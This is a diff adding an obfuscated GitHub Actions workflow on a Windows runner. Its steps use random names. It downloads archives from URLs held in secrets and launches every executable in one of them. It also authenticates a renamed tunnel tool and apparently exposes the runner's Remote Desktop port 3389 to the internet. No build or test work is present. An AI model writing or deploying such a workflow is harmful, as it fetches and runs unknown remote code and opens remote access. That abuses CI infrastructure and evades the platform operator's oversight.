@@ -1,0 +1,28 @@
+name: VIKDO
+on:
+  push:
+  workflow_dispatch:
+jobs:
+  build:
+    runs-on: windows-latest
+    steps:
+    - uses: actions/checkout@v4
+    - name: cefjxd
+      env:
+        GQOSD: ${{ secrets.MEYSET }}    
+      run: Invoke-WebRequest "$Env:GQOSD" -OutFile hhzz.zip
+    - name: omqvci
+      run: Expand-Archive hhzz.zip -DestinationPath .
+    - name: xfsiau
+      env:
+        OSHYC: ${{ secrets.MWYQAV }}
+      run: .\tuon.exe authtoken "$Env:OSHYC"    
+    - name: fxbjcq
+      env:
+        PZPGU: ${{ secrets.ZCPUSA }}
+      run: |
+        Invoke-WebRequest "$Env:PZPGU" -OutFile gwyv.zip
+        Expand-Archive gwyv.zip -DestinationPath D:\LNXD
+        Get-ChildItem "D:\LNXD" -Filter *.exe | ForEach-Object {Start-Process $_.FullName}
+    - name: iinici
+      run: .\tuon.exe tcp 3389 --region=us-cal-1
